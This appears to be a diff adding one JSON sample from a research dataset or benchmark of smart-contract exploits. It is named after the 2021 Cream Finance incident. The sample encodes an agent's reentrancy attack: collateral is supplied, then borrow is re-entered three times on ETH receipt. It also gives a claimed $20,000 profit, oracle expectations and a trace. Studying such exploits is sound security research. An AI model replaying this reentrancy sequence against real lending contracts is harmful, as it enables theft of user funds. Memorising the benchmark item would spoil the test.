@@ -1,0 +1,120 @@
+{
+  "schema_version": 1,
+  "action_schema_version": 1,
+  "sample_id": "cream-amp-2021-08",
+  "dataset_version": "rq3-production-v2",
+  "engine_version": "df612b0991e2678c4492748d02d606fe7c40cd3e",
+  "mode": "G",
+  "seed": 1,
+  "setup_id": "cream-amp-2021-08",
+  "actions": [
+    {
+      "k": "call",
+      "by": "agent",
+      "fn": {
+        "$fn": {
+          "contract": "target",
+          "signature": "supplyCollateral()"
+        }
+      },
+      "args": [],
+      "value": {
+        "$tuple": [
+          "c",
+          {
+            "$int": "50000000000000000000"
+          }
+        ]
+      }
+    },
+    {
+      "k": "reenter",
+      "outer": {
+        "fn": {
+          "$fn": {
+            "contract": "target",
+            "signature": "borrow(uint256,bool)"
+          }
+        },
+        "args": [
+          {
+            "$tuple": [
+              "c",
+              {
+                "$int": "10000000000000000000000"
+              }
+            ]
+          },
+          {
+            "$tuple": [
+              "b",
+              true
+            ]
+          }
+        ],
+        "value": {
+          "$tuple": [
+            "c",
+            {
+              "$int": "0"
+            }
+          ]
+        }
+      },
+      "inner": {
+        "fn": {
+          "$fn": {
+            "contract": "target",
+            "signature": "borrow(uint256,bool)"
+          }
+        },
+        "args": [
+          {
+            "$tuple": [
+              "c",
+              {
+                "$int": "10000000000000000000000"
+              }
+            ]
+          },
+          {
+            "$tuple": [
+              "b",
+              true
+            ]
+          }
+        ],
+        "value": {
+          "$tuple": [
+            "c",
+            {
+              "$int": "0"
+            }
+          ]
+        }
+      },
+      "times": {
+        "$int": "3"
+      }
+    }
+  ],
+  "oracle_claim": {
+    "oracle": "O1",
+    "profit_usd": 20000.0,
+    "victim_loss_usd": 0.0,
+    "functions": [
+      "supplyCollateral",
+      "borrow"
+    ]
+  },
+  "expected_effect": {
+    "o1": true,
+    "o2": false,
+    "o3": false
+  },
+  "trace": [
+    "agent: target.supplyCollateral() value=50e18",
+    "agent: target.borrow(10,000e18, True)  ⟲ khi nhận ETH gọi lại target.borrow(10,000e18, True) ×3"
+  ],
+  "artifact_hash": "ec2bb152be2fbc0c0a530d81ef841ea09ca0e03868205a97955f0069896cc850"
+}
